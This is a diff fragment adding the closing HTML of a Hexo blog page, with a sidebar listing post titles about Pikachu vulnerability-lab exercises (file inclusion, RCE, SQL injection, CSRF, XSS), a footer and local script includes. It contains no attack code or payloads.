+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/12/02/ch5-7-pikachu-file-inclusion/">Pikachu File Inclusion</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/02/ch5-6-pikachu-rce/">Pikachu RCE</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/26/ch5-5-pikachu-sqli/">Pikachu SQL-Inject</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/26/ch5-4-pikachu-csrf/">Pikachu CSRF</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/24/ch5-3-pikachu-xss/">Pikachu XSS</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 JMJ<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
